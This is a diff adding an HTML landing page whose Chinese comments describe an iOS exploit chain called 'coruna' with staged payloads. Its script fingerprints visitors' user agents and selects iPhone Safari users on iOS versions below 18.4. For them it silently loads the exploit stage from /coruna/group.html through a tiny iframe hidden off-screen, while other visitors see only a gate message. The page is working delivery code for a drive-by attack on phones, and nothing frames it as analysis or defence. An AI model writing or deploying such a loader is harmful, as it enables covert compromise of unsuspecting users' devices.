@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover" />
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+<title>expires</title>
+<style>
+  html,body{margin:0;padding:0;width:100%;height:100%;background:#000;color:#9f9;overflow:hidden;-webkit-text-size-adjust:100%}
+  #_gate_msg{position:fixed;inset:0;display:none;align-items:center;justify-content:center;padding:24px;box-sizing:border-box;font:14px/1.4 -apple-system,sans-serif;text-align:center;white-space:pre-wrap;z-index:1}
+</style>
+</head>
+<body>
+<div id="_gate_msg"></div>
+<script>
+/* iOS <= 18.3 -> 老链（coruna: 13.0 - 17.2.1，Stage1/2/3 + payloads）
+ * 老链目录按 /coruna/ 挂载，里面要有 group.html / platform_module.js /
+ * utility_module.js / Stage3_VariantB.js / payloads/ 。 */
+(function () {
+  var ua = navigator.userAgent;
+  function showGate(msg) {
+    var el = document.getElementById('_gate_msg');
+    if (el) { el.style.display = 'flex'; el.textContent = msg; }
+  }
+  try {
+    var m = ua.match(/iPhone OS (\d+)[_.](\d+)/) || ua.match(/OS (\d+)[_.](\d+)/);
+    var major = m ? parseInt(m[1], 10) : 0;
+    var minor = m ? parseInt(m[2], 10) : 0;
+    var isIPhone = /iPhone/.test(ua);
+    var isSafari = /Safari/.test(ua) && !/CriOS|FxiOS|OPiOS|EdgiOS|Googlebot|HeadlessChrome/.test(ua);
+
+    if (!isIPhone) return showGate('not iPhone');
+    if (!m) return showGate('no iOS UA');
+    if (major > 18 || (major === 18 && minor >= 4)) return showGate('out of legacy band: iOS ' + major + '.' + minor);
+    if (!isSafari) return showGate('not Safari');
+
+    var s = document.createElement('script');
+    s.type = 'text/javascript';
+    s.src = '/coruna/group.html?t=' + Date.now();
+    // group.html 是带脚本的页面，用 iframe 挂更稳
+    var f = document.createElement('iframe');
+    f.src = '/coruna/group.html?t=' + Date.now();
+    f.style.cssText = 'position:fixed;top:-400px;left:-400px;width:10px;height:10px;border:0';
+    document.body.appendChild(f);
+  } catch (e) {
+    showGate('legacy exception ' + String(e));
+  }
+})();
+</script>
+</body>
+</html>
